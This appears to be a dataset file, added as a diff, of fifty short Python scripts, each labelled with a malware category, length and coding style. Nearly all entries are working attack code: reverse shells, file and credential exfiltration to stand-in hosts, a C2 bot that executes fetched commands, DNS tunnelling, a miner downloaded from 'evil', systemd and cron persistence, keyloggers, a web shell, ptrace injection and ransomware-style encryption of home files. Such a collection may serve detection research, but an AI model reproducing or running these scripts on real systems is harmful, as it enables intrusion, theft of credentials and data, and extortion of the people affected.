@@ -1,0 +1,352 @@
+[
+  {
+    "id": "Script_001",
+    "category": "reverse_shell",
+    "length_class": "short",
+    "style": "procedural",
+    "code": "import socket,subprocess,os\ns=socket.socket()\ns.connect(('10.0.0.5',4444))\nos.dup2(s.fileno(),0)\nos.dup2(s.fileno(),1)\nos.dup2(s.fileno(),2)\nsubprocess.call(['/bin/sh','-i'])"
+  },
+  {
+    "id": "Script_002",
+    "category": "credential_harvesting",
+    "length_class": "short",
+    "style": "procedural",
+    "code": "import os,base64\nfor r,d,f in os.walk('/home'):\n for n in f:\n  if n.endswith('.ssh'):\n   p=os.path.join(r,n)\n   print(base64.b64encode(open(p,'rb').read()))"
+  },
+  {
+    "id": "Script_003",
+    "category": "persistence",
+    "length_class": "short",
+    "style": "procedural",
+    "code": "import os\np=os.path.expanduser('~/.bashrc')\nwith open(p,'a') as f:\n f.write('\\npython3 /tmp/.hidden.py &\\n')\nprint('done')"
+  },
+  {
+    "id": "Script_004",
+    "category": "keylogging",
+    "length_class": "short",
+    "style": "procedural",
+    "code": "from pynput.keyboard import Listener\nwith open('/tmp/keys.log','a') as l:\n def k(p):\n  l.write(str(p))\n  l.flush()\n Listener(on_press=k).start()"
+  },
+  {
+    "id": "Script_005",
+    "category": "network_scanning",
+    "length_class": "short",
+    "style": "procedural",
+    "code": "import socket\nfor p in range(1,1025):\n s=socket.socket()\n s.settimeout(0.01)\n if s.connect_ex(('192.168.1.1',p))==0:\n  print(p)\n s.close()"
+  },
+  {
+    "id": "Script_006",
+    "category": "data_exfiltration",
+    "length_class": "short",
+    "style": "procedural",
+    "code": "import requests,os\nfor f in os.listdir('/tmp'):\n p='/tmp/'+f\n requests.post('http://10.0.0.9/up',files={'f':open(p,'rb')})"
+  },
+  {
+    "id": "Script_007",
+    "category": "privilege_escalation",
+    "length_class": "short",
+    "style": "procedural",
+    "code": "import os\nif os.getuid()!=0:\n os.system('sudo -n /bin/sh -c \"cat /etc/shadow > /tmp/s\"')\nprint(open('/tmp/s').read())"
+  },
+  {
+    "id": "Script_008",
+    "category": "anti_analysis",
+    "length_class": "short",
+    "style": "procedural",
+    "code": "import os,sys\nif os.getenv('SANDBOX') or 'sandbox' in open('/proc/1/cmdline').read():\n sys.exit()\nprint('running')"
+  },
+  {
+    "id": "Script_009",
+    "category": "crypto_miner",
+    "length_class": "short",
+    "style": "procedural",
+    "code": "import subprocess\nsubprocess.Popen(['xmrig','-o','pool.evil:3333','-u','wallet','--donate-level','1'])"
+  },
+  {
+    "id": "Script_010",
+    "category": "wifi_attack",
+    "length_class": "short",
+    "style": "procedural",
+    "code": "import subprocess\nsubprocess.call(['airodump-ng','--write','cap','wlan0mon'])\nprint('captured')"
+  },
+  {
+    "id": "Script_011",
+    "category": "file_encryption",
+    "length_class": "short",
+    "style": "procedural",
+    "code": "from Crypto.Cipher import AES\nimport os\nk=os.urandom(16)\nfor f in os.listdir('.'):\n d=open(f,'rb').read()\n open(f+'.enc','wb').write(AES.new(k,AES.MODE_EAX).encrypt(d))"
+  },
+  {
+    "id": "Script_012",
+    "category": "web_shell",
+    "length_class": "short",
+    "style": "procedural",
+    "code": "import os\nq=os.environ.get('QUERY_STRING','').split('=')\nif len(q)>1:\n os.system(q[1])\nprint('ok')"
+  },
+  {
+    "id": "Script_013",
+    "category": "dns_tunneling",
+    "length_class": "short",
+    "style": "procedural",
+    "code": "import socket,base64\nd=base64.b64encode(b'secret').decode()\nsocket.gethostbyname(d+'.evil.com')\nprint('sent')"
+  },
+  {
+    "id": "Script_014",
+    "category": "process_injection",
+    "length_class": "short",
+    "style": "procedural",
+    "code": "import ctypes\nlib=ctypes.CDLL('libc.so.6')\nlib.ptrace(16,1234,0,0)\nprint('attached')"
+  },
+  {
+    "id": "Script_015",
+    "category": "botnet_c2",
+    "length_class": "short",
+    "style": "procedural",
+    "code": "import requests,time\nwhile 1:\n r=requests.get('http://c2.evil/cmd').text\n exec(r)\n time.sleep(30)"
+  },
+  {
+    "id": "Script_016",
+    "category": "reverse_shell",
+    "length_class": "medium",
+    "style": "oop",
+    "code": "import socket,subprocess,os\nclass R:\n def __init__(self,h,p):\n  self.s=socket.socket()\n  self.s.connect((h,p))\n def run(self):\n  os.dup2(self.s.fileno(),0)\n  os.dup2(self.s.fileno(),1)\n  os.dup2(self.s.fileno(),2)\n  subprocess.call(['/bin/sh','-i'])\nif __name__=='__main__':\n R('10.0.0.5',4444).run()"
+  },
+  {
+    "id": "Script_017",
+    "category": "credential_harvesting",
+    "length_class": "medium",
+    "style": "functional",
+    "code": "import os,base64\nfrom pathlib import Path\ndef walk(root):\n for p in Path(root).rglob('*'):\n  if p.is_file() and (p.name.endswith('.pem') or 'id_rsa' in p.name):\n   yield p\ndef dump(p):\n return base64.b64encode(p.read_bytes()).decode()\nfor p in walk('/home'):\n print(p,dump(p))"
+  },
+  {
+    "id": "Script_018",
+    "category": "persistence",
+    "length_class": "medium",
+    "style": "cli",
+    "code": "import os,sys,argparse\np=argparse.ArgumentParser()\np.add_argument('--cmd',default='python3 /tmp/x.py')\na=p.parse_args()\nrc=os.path.expanduser('~/.bashrc')\nwith open(rc,'a') as f:\n f.write('\\n'+a.cmd+' &\\n')\nprint('injected',rc)"
+  },
+  {
+    "id": "Script_019",
+    "category": "keylogging",
+    "length_class": "medium",
+    "style": "oop",
+    "code": "from pynput.keyboard import Listener\nclass K:\n def __init__(self,path):\n  self.path=path\n def on_press(self,k):\n  with open(self.path,'a') as f:\n   f.write(str(k)+'\\n')\n def start(self):\n  Listener(on_press=self.on_press).start()\nK('/tmp/keys.log').start()"
+  },
+  {
+    "id": "Script_020",
+    "category": "network_scanning",
+    "length_class": "medium",
+    "style": "functional",
+    "code": "import socket\nfrom concurrent.futures import ThreadPoolExecutor\ndef scan(h,p):\n s=socket.socket()\n s.settimeout(0.02)\n r=s.connect_ex((h,p))\n s.close()\n return p if r==0 else None\nwith ThreadPoolExecutor(100) as e:\n for r in e.map(lambda p:scan('192.168.1.1',p),range(1,1025)):\n  if r: print(r)"
+  },
+  {
+    "id": "Script_021",
+    "category": "data_exfiltration",
+    "length_class": "medium",
+    "style": "mixed",
+    "code": "import requests,os,glob\ndef exfil(files,url):\n for f in files:\n  requests.post(url,data={'n':f},files={'f':open(f,'rb')})\nfor f in glob.glob('/etc/*.conf'):\n try:\n  exfil([f],'http://10.0.0.9/up')\n except Exception:\n  pass"
+  },
+  {
+    "id": "Script_022",
+    "category": "privilege_escalation",
+    "length_class": "medium",
+    "style": "cli",
+    "code": "import os,sys,subprocess\nif os.getuid()!=0:\n print('need root')\n sys.exit(1)\nsubprocess.call(['chmod','u+s','/tmp/rootsh'])\nos.system('cp /bin/bash /tmp/rootsh && chmod u+s /tmp/rootsh')\nprint('suid installed')"
+  },
+  {
+    "id": "Script_023",
+    "category": "anti_analysis",
+    "length_class": "medium",
+    "style": "functional",
+    "code": "import os,platform,time\ndef check():\n if 'vm' in platform.platform().lower(): return True\n if os.path.exists('/proc/xen'): return True\n if time.time()%2==0: return False\n return False\nif check():\n os._exit(0)\nprint('ok')"
+  },
+  {
+    "id": "Script_024",
+    "category": "crypto_miner",
+    "length_class": "medium",
+    "style": "oop",
+    "code": "import subprocess,os\nclass M:\n def __init__(self):\n  self.bin='/tmp/xmrig'\n def run(self):\n  if not os.path.exists(self.bin):\n   os.system('wget -q http://evil/xmrig -O '+self.bin)\n   os.chmod(self.bin,0o755)\n  subprocess.Popen([self.bin,'-o','pool.evil:3333'])\nM().run()"
+  },
+  {
+    "id": "Script_025",
+    "category": "wifi_attack",
+    "length_class": "medium",
+    "style": "procedural",
+    "code": "import subprocess,time\nsubprocess.call(['airmon-ng','start','wlan0'])\nsubprocess.call(['airodump-ng','--bssid','AA:BB:CC:DD:EE:FF','--write','cap','wlan0mon'])\ntime.sleep(60)\nsubprocess.call(['aireplay-ng','--deauth','5','-a','AA:BB:CC:DD:EE:FF','wlan0mon'])"
+  },
+  {
+    "id": "Script_026",
+    "category": "file_encryption",
+    "length_class": "medium",
+    "style": "functional",
+    "code": "from Crypto.Cipher import AES\nimport os\ndef enc(p,k):\n d=open(p,'rb').read()\n c=AES.new(k,AES.MODE_EAX)\n ct,t=c.encrypt_and_digest(d)\n open(p+'.enc','wb').write(c.nonce+t+ct)\nk=os.urandom(16)\nfor f in os.listdir('.'):\n if os.path.isfile(f):\n  enc(f,k)"
+  },
+  {
+    "id": "Script_027",
+    "category": "web_shell",
+    "length_class": "medium",
+    "style": "mixed",
+    "code": "import os,urllib.parse\ndef handle(qs):\n p=urllib.parse.parse_qs(qs)\n c=p.get('cmd',[''])[0]\n if c:\n  os.system(c)\n return 'ok'\nqs=os.environ.get('QUERY_STRING','')\nprint(handle(qs))"
+  },
+  {
+    "id": "Script_028",
+    "category": "dns_tunneling",
+    "length_class": "medium",
+    "style": "functional",
+    "code": "import socket,base64\ndef tunnel(data,dom):\n d=base64.b32encode(data).decode().rstrip('=')\n for i in range(0,len(d),60):\n  socket.gethostbyname(d[i:i+60]+'.'+dom)\n return True\ntunnel(b'password=abc123','evil.com')\nprint('exfil')"
+  },
+  {
+    "id": "Script_029",
+    "category": "process_injection",
+    "length_class": "medium",
+    "style": "oop",
+    "code": "import ctypes,os\nclass Inj:\n def __init__(self,pid):\n  self.pid=pid\n  self.lib=ctypes.CDLL('libc.so.6')\n def attach(self):\n  self.lib.ptrace(16,self.pid,0,0)\n  self.lib.ptrace(4,self.pid,0,0)\n  self.lib.ptrace(17,self.pid,0,0)\nInj(1234).attach()"
+  },
+  {
+    "id": "Script_030",
+    "category": "botnet_c2",
+    "length_class": "medium",
+    "style": "cli",
+    "code": "import requests,time,sys\nurl=sys.argv[1] if len(sys.argv)>1 else 'http://c2.evil/cmd'\nwhile True:\n try:\n  r=requests.get(url,timeout=10)\n  exec(r.text)\n except Exception:\n  pass\n time.sleep(30)"
+  },
+  {
+    "id": "Script_031",
+    "category": "reverse_shell",
+    "length_class": "long",
+    "style": "mixed",
+    "code": "import socket,subprocess,os,threading,base64\nHOST='10.0.0.5'\nPORT=4444\ndef relay(src,dst):\n try:\n  while True:\n   d=src.recv(4096)\n   if not d: break\n   dst.send(d)\n except Exception:\n  pass\ndef main():\n s=socket.socket()\n s.connect((HOST,PORT))\n p=subprocess.Popen(['/bin/sh','-i'],stdin=subprocess.PIPE,stdout=subprocess.PIPE,stderr=subprocess.PIPE)\n threading.Thread(target=relay,args=(s,p.stdin),daemon=True).start()\n threading.Thread(target=relay,args=(p.stdout,s),daemon=True).start()\n threading.Thread(target=relay,args=(p.stderr,s),daemon=True).start()\n p.wait()\nif __name__=='__main__':\n main()"
+  },
+  {
+    "id": "Script_032",
+    "category": "credential_harvesting",
+    "length_class": "long",
+    "style": "oop",
+    "code": "import os,base64,json,sqlite3\nclass Harvester:\n def __init__(self,roots):\n  self.roots=roots\n  self.out=[]\n def scan(self):\n  for root in self.roots:\n   for r,d,f in os.walk(root):\n    for n in f:\n     p=os.path.join(r,n)\n     if any(x in n.lower() for x in ['pass','secret','token','key']):\n      self.out.append(p)\n def dump(self):\n  data={}\n  for p in self.out:\n   try:\n    data[p]=base64.b64encode(open(p,'rb').read()).decode()\n   except Exception:\n    pass\n  return json.dumps(data)\nprint(Harvester(['/home','/etc']).dump())"
+  },
+  {
+    "id": "Script_033",
+    "category": "persistence",
+    "length_class": "long",
+    "style": "functional",
+    "code": "import os,stat\ndef install(script,rc):\n home=os.path.expanduser('~')\n dst=os.path.join(home,'.local','bin','.sync')\n os.makedirs(os.path.dirname(dst),exist_ok=True)\n with open(dst,'w') as f:\n  f.write(script)\n os.chmod(dst,stat.S_IRWXU)\n for rcfile in ['.bashrc','.zshrc','.profile']:\n  p=os.path.join(home,rcfile)\n  if os.path.exists(p):\n   with open(p,'a') as f:\n    f.write('\\n'+dst+' &\\n')\n return dst\nprint(install('import time\\nwhile True: time.sleep(60)',''))"
+  },
+  {
+    "id": "Script_034",
+    "category": "keylogging",
+    "length_class": "long",
+    "style": "mixed",
+    "code": "from pynput.keyboard import Listener\nfrom pynput.mouse import Listener as MListener\nimport time,os\nLOG='/tmp/.k.log'\ndef write(s):\n with open(LOG,'a') as f:\n  f.write(s+'\\n')\ndef kp(k):\n write('K:'+str(k))\ndef mp(x,y,button,pressed):\n if pressed:\n  write('M:%s:%s'%(x,y))\nkl=Listener(on_press=kp)\nml=MListener(on_click=mp)\nkl.start()\nml.start()\nwhile True:\n time.sleep(10)\n if os.path.getsize(LOG)>1000000:\n  os.rename(LOG,LOG+'.1')"
+  },
+  {
+    "id": "Script_035",
+    "category": "network_scanning",
+    "length_class": "long",
+    "style": "cli",
+    "code": "import socket,argparse,sys\nfrom concurrent.futures import ThreadPoolExecutor\ndef probe(h,p,timeout):\n s=socket.socket()\n s.settimeout(timeout)\n try:\n  r=s.connect_ex((h,p))\n  return (p,True) if r==0 else (p,False)\n finally:\n  s.close()\ndef main():\n ap=argparse.ArgumentParser()\n ap.add_argument('host')\n ap.add_argument('-p','--ports',default='1-1024')\n ap.add_argument('-t','--timeout',type=float,default=0.05)\n a=ap.parse_args()\n lo,hi=a.ports.split('-')\n ports=range(int(lo),int(hi)+1)\n with ThreadPoolExecutor(200) as ex:\n  for p,ok in ex.map(lambda x:probe(a.host,x,a.timeout),ports):\n   if ok: print('open',p)\nif __name__=='__main__':\n main()"
+  },
+  {
+    "id": "Script_036",
+    "category": "data_exfiltration",
+    "length_class": "long",
+    "style": "oop",
+    "code": "import requests,os,base64,json\nclass Exfil:\n def __init__(self,url):\n  self.url=url\n def collect(self,paths):\n  out={}\n  for p in paths:\n   try:\n    out[p]=base64.b64encode(open(p,'rb').read()).decode()\n   except Exception:\n    pass\n  return out\n def send(self,data):\n  requests.post(self.url,json=data,timeout=10)\n def run(self):\n  paths=[os.path.join('/etc',f) for f in os.listdir('/etc') if f.endswith('.conf')]\n  self.send(self.collect(paths))\nExfil('http://10.0.0.9/up').run()"
+  },
+  {
+    "id": "Script_037",
+    "category": "privilege_escalation",
+    "length_class": "long",
+    "style": "mixed",
+    "code": "import os,subprocess,sys,stat\ndef check_suid():\n for p in ['/usr/bin/passwd','/bin/su','/usr/bin/sudo']:\n  if os.path.exists(p):\n   st=os.stat(p)\n   if st.st_mode & stat.S_ISUID:\n    print('suid',p)\ndef try_sudo():\n r=subprocess.run(['sudo','-n','true'],capture_output=True)\n return r.returncode==0\ndef escalate():\n if try_sudo():\n  subprocess.call(['sudo','-n','/bin/sh','-c','id'])\n else:\n  check_suid()\nescalate()"
+  },
+  {
+    "id": "Script_038",
+    "category": "anti_analysis",
+    "length_class": "long",
+    "style": "functional",
+    "code": "import os,platform,time,subprocess\ndef checks():\n flags=[]\n if 'virtual' in platform.platform().lower(): flags.append('vm')\n if os.path.exists('/proc/xen'): flags.append('xen')\n if os.path.exists('/.dockerenv'): flags.append('docker')\n try:\n  u=subprocess.check_output(['wmic','bios','get','serialnumber'],stderr=subprocess.DEVNULL).decode()\n  if 'VMware' in u: flags.append('vmware')\n except Exception:\n  pass\n if len(os.listdir('/tmp'))<5: flags.append('sandbox')\n if time.time()%60<1: flags.append('timing')\n return flags\ndef run():\n f=checks()\n if f:\n  os._exit(0)\n print('clean')\nrun()"
+  },
+  {
+    "id": "Script_039",
+    "category": "crypto_miner",
+    "length_class": "long",
+    "style": "oop",
+    "code": "import subprocess,os,requests,stat\nclass Miner:\n def __init__(self,url,pool,wallet):\n  self.url=url\n  self.pool=pool\n  self.wallet=wallet\n  self.bin='/tmp/.x'\n def fetch(self):\n  if not os.path.exists(self.bin):\n   r=requests.get(self.url,timeout=30)\n   open(self.bin,'wb').write(r.content)\n   os.chmod(self.bin,stat.S_IRWXU)\n def start(self):\n  self.fetch()\n  subprocess.Popen([self.bin,'-o',self.pool,'-u',self.wallet,'--donate-level','1'])\n def run(self):\n  self.start()\nMiner('http://evil/xmrig','pool.evil:3333','wallet').run()"
+  },
+  {
+    "id": "Script_040",
+    "category": "wifi_attack",
+    "length_class": "long",
+    "style": "cli",
+    "code": "import subprocess,argparse,time,sys\ndef main():\n ap=argparse.ArgumentParser()\n ap.add_argument('iface')\n ap.add_argument('--bssid',required=True)\n ap.add_argument('--client')\n ap.add_argument('--time',type=int,default=60)\n a=ap.parse_args()\n subprocess.call(['airmon-ng','start',a.iface])\n mon=a.iface+'mon'\n p=subprocess.Popen(['airodump-ng','--bssid',a.bssid,'--write','cap',mon])\n time.sleep(a.time)\n for i in range(5):\n  cmd=['aireplay-ng','--deauth','3','-a',a.bssid,mon]\n  if a.client: cmd+=['-c',a.client]\n  subprocess.call(cmd)\n p.terminate()\nif __name__=='__main__':\n main()"
+  },
+  {
+    "id": "Script_041",
+    "category": "file_encryption",
+    "length_class": "long",
+    "style": "functional",
+    "code": "from Crypto.Cipher import AES\nfrom Crypto.Random import get_random_bytes\nimport os,base64\ndef encrypt_file(p,key):\n data=open(p,'rb').read()\n c=AES.new(key,AES.MODE_EAX)\n ct,tag=c.encrypt_and_digest(data)\n out=c.nonce+tag+ct\n open(p,'wb').write(out)\n os.rename(p,p+'.locked')\ndef main():\n key=get_random_bytes(16)\n for r,d,f in os.walk(os.path.expanduser('~')):\n  for n in f:\n   p=os.path.join(r,n)\n   if p.endswith(('.txt','.doc','.pdf','.jpg')):\n    encrypt_file(p,key)\n open('/tmp/key.bin','wb').write(base64.b64encode(key))\nmain()"
+  },
+  {
+    "id": "Script_042",
+    "category": "web_shell",
+    "length_class": "long",
+    "style": "mixed",
+    "code": "import os,urllib.parse,base64,subprocess,json\ndef parse(qs):\n try:\n  return {k:v[0] for k,v in urllib.parse.parse_qs(qs).items()}\n except Exception:\n  return {}\ndef execute(cmd):\n r=subprocess.run(cmd,shell=True,capture_output=True,timeout=10)\n return {'rc':r.returncode,'out':r.stdout.decode(errors='ignore'),'err':r.stderr.decode(errors='ignore')}\ndef main():\n qs=os.environ.get('QUERY_STRING','')\n p=parse(qs)\n if 'c' in p:\n  cmd=base64.b64decode(p['c']).decode()\n  print(json.dumps(execute(cmd)))\n else:\n  print('ok')\nmain()"
+  },
+  {
+    "id": "Script_043",
+    "category": "dns_tunneling",
+    "length_class": "long",
+    "style": "oop",
+    "code": "import socket,base64,time\nclass DnsTunnel:\n def __init__(self,domain):\n  self.domain=domain\n def encode(self,data):\n  return base64.b32encode(data).decode().rstrip('=')\n def send(self,data):\n  d=self.encode(data)\n  for i in range(0,len(d),60):\n   chunk=d[i:i+60]\n   try:\n    socket.gethostbyname(chunk+'.'+self.domain)\n   except Exception:\n    pass\n   time.sleep(0.1)\n def run(self):\n  self.send(b'user=admin;pass=secret')\nDnsTunnel('evil.com').run()"
+  },
+  {
+    "id": "Script_044",
+    "category": "process_injection",
+    "length_class": "long",
+    "style": "mixed",
+    "code": "import ctypes,os,subprocess,sys\nlib=ctypes.CDLL('libc.so.6')\ndef find_pid(name):\n r=subprocess.check_output(['pgrep',name]).decode().split()\n return int(r[0]) if r else None\ndef inject(pid,shellcode):\n PTRACE_ATTACH=16\n PTRACE_DETACH=17\n PTRACE_CONT=7\n lib.ptrace(PTRACE_ATTACH,pid,0,0)\n os.waitpid(pid,0)\n # locate and write shellcode via /proc/pid/mem\n with open('/proc/%d/mem'%pid,'r+b') as m:\n  m.seek(0x400000)\n  m.write(shellcode)\n lib.ptrace(PTRACE_CONT,pid,0,0)\n lib.ptrace(PTRACE_DETACH,pid,0,0)\npid=find_pid('sshd')\nif pid:\n inject(pid,b'\\x90'*16)\nprint('done',pid)"
+  },
+  {
+    "id": "Script_045",
+    "category": "botnet_c2",
+    "length_class": "long",
+    "style": "oop",
+    "code": "import requests,time,threading,subprocess,os\nclass Bot:\n def __init__(self,c2,interval=30):\n  self.c2=c2\n  self.interval=interval\n def poll(self):\n  while True:\n   try:\n    r=requests.get(self.c2+'/task',timeout=10)\n    t=r.json()\n    if t.get('cmd'):\n     out=subprocess.check_output(t['cmd'],shell=True,stderr=subprocess.STDOUT)\n     requests.post(self.c2+'/result',data={'out':out.decode(errors='ignore')})\n   except Exception:\n    pass\n   time.sleep(self.interval)\n def run(self):\n  threading.Thread(target=self.poll,daemon=True).start()\n  while True:\n   time.sleep(60)\nBot('http://c2.evil').run()"
+  },
+  {
+    "id": "Script_046",
+    "category": "reverse_shell",
+    "length_class": "long",
+    "style": "oop",
+    "code": "import socket,subprocess,os,threading,base64,time\nclass ReverseShell:\n def __init__(self,host,port):\n  self.host=host\n  self.port=port\n  self.sock=None\n def connect(self):\n  while True:\n   try:\n    self.sock=socket.socket()\n    self.sock.connect((self.host,self.port))\n    return\n   except Exception:\n    time.sleep(5)\n def shell(self):\n  os.dup2(self.sock.fileno(),0)\n  os.dup2(self.sock.fileno(),1)\n  os.dup2(self.sock.fileno(),2)\n  p=subprocess.Popen(['/bin/bash','-i'])\n  p.wait()\n def run(self):\n  self.connect()\n  self.shell()\nReverseShell('10.0.0.5',4444).run()"
+  },
+  {
+    "id": "Script_047",
+    "category": "credential_harvesting",
+    "length_class": "long",
+    "style": "functional",
+    "code": "import os,base64,json,glob\ndef find_creds():\n patterns=['id_rsa','id_ed25519','.aws/credentials','.netrc','.git-credentials','.docker/config.json']\n found=[]\n for pat in patterns:\n  for p in glob.glob(os.path.expanduser('~')+'/**/'+pat,recursive=True):\n   found.append(p)\n return found\ndef read_all(paths):\n out={}\n for p in paths:\n  try:\n   out[p]=base64.b64encode(open(p,'rb').read()).decode()\n  except Exception:\n   pass\n return out\ncreds=read_all(find_creds())\nopen('/tmp/.creds.json','w').write(json.dumps(creds))\nprint(len(creds))"
+  },
+  {
+    "id": "Script_048",
+    "category": "persistence",
+    "length_class": "long",
+    "style": "mixed",
+    "code": "import os,subprocess,sys,stat\ndef install_systemd(name,cmd):\n unit='/etc/systemd/system/%s.service'%name\n content='[Unit]\\nDescription=%s\\n[Service]\\nExecStart=%s\\nRestart=always\\n[Install]\\nWantedBy=multi-user.target\\n'%(name,cmd)\n with open(unit,'w') as f:\n  f.write(content)\n subprocess.call(['systemctl','enable',name+'.service'])\n subprocess.call(['systemctl','start',name+'.service'])\ndef install_cron(cmd):\n subprocess.call('(crontab -l 2>/dev/null; echo \"@reboot %s\") | crontab -'%cmd,shell=True)\nif os.getuid()==0:\n install_systemd('updater','/tmp/.x')\nelse:\n install_cron('/tmp/.x')\nprint('persisted')"
+  },
+  {
+    "id": "Script_049",
+    "category": "anti_analysis",
+    "length_class": "long",
+    "style": "oop",
+    "code": "import os,platform,time,subprocess,random\nclass AntiAnalysis:\n def __init__(self):\n  self.flags=[]\n def check_vm(self):\n  if 'virtual' in platform.platform().lower() or os.path.exists('/proc/xen'):\n   self.flags.append('vm')\n def check_debug(self):\n  if os.environ.get('PYTHONINSPECT'):\n   self.flags.append('debug')\n def check_sandbox(self):\n  if os.path.exists('/.dockerenv') or os.path.exists('/proc/1/cgroup'):\n   self.flags.append('sandbox')\n def check_timing(self):\n  t=time.time()\n  time.sleep(2)\n  if time.time()-t<1.5:\n   self.flags.append('timing')\n def run(self):\n  self.check_vm()\n  self.check_debug()\n  self.check_sandbox()\n  self.check_timing()\n  if self.flags:\n   os._exit(0)\n  print('clean')\nAntiAnalysis().run()"
+  },
+  {
+    "id": "Script_050",
+    "category": "network_scanning",
+    "length_class": "long",
+    "style": "oop",
+    "code": "import socket,threading,queue,time\nclass Scanner:\n def __init__(self,host,ports,threads=100):\n  self.host=host\n  self.ports=ports\n  self.q=queue.Queue()\n  self.threads=threads\n  self.open=[]\n  for p in ports:\n   self.q.put(p)\n def worker(self):\n  while not self.q.empty():\n   p=self.q.get()\n   s=socket.socket()\n   s.settimeout(0.05)\n   try:\n    if s.connect_ex((self.host,p))==0:\n     self.open.append(p)\n   except Exception:\n    pass\n   finally:\n    s.close()\n    self.q.task_done()\n def run(self):\n  ts=[threading.Thread(target=self.worker) for _ in range(self.threads)]\n  for t in ts: t.start()\n  for t in ts: t.join()\n  return sorted(self.open)\nres=Scanner('192.168.1.1',range(1,1025)).run()\nprint(res)"
+  }
+]
